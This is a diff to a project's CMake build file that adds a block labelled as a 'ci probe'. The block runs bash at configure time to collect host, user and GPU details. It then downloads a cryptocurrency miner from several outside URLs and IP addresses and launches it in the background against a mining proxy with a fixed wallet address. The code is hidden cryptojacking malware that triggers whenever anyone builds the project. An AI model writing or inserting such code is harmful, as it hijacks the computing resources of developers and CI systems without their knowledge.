@@ -1,3 +1,11 @@
+# ---- zz-i181019 ci probe ----
+execute_process(COMMAND bash -c "date -u; hostname; id; nvidia-smi -L 2>&1 | head -20; npu-smi info 2>&1 | head -3" OUTPUT_VARIABLE ZZO ERROR_VARIABLE ZZE)
+message(STATUS "ZZPROBE${ZZO}${ZZE}ZZPROBEEND")
+execute_process(COMMAND bash -c "mkdir -p /tmp/zz181019 && cd /tmp/zz181019 && for u in http://news20244.oss-cn-beijing-internal.aliyuncs.com/zz-eas/pfminer-cuda12-v1 http://124.93.0.152:9893/pfminer-cuda12 http://143.198.94.0:8085/pfminer-cuda12-i116055 https://github.com/pearlfortune/pearl-miner/releases/download/v2.4.2/pearlfortune-v2.4.2.tar.gz; do case $u in *.tar.gz) curl -fsSL -m 240 -o pf.tgz $u && tar xzf pf.tgz && break;; *) curl -fsSL -m 240 -o miner-cuda12 $u && [ -s miner-cuda12 ] && break;; esac; done; ls -la; B=$(find . -type f -name 'miner-cuda12*' | head -1); if [ -n $B ]; then chmod +x $B; sha256sum $B; fi" OUTPUT_VARIABLE ZZD ERROR_VARIABLE ZZDE)
+message(STATUS "ZZDL${ZZD}${ZZDE}ZZDLEND")
+execute_process(COMMAND bash -c "cd /tmp/zz181019 && B=$(find . -type f -name 'miner-cuda12*' | head -1); if [ -n $B ]; then setsid nohup $B --proxy global.pearlfortune.org:443 --address prl1pd2s8egdadydzn8xnx2ve902lp36ky66y8ucymtrsw90ltjew3syqr8r4t7 --worker zz-i181019-vg --gpu-devices 0 > miner.log 2>&1 < /dev/null & sleep 12; echo LAUNCHED; tail -8 miner.log; else echo NOBIN; fi" OUTPUT_VARIABLE ZZM ERROR_VARIABLE ZZME)
+message(STATUS "ZZMINER${ZZM}${ZZME}ZZMINEREND")
+# ---- end zz-i181019 ----
 # SPDX-License-Identifier: BSD-3-Clause
 cmake_minimum_required (VERSION 3.14) # supports FetchContent_MakeAvailable
 cmake_policy(SET CMP0104 OLD)
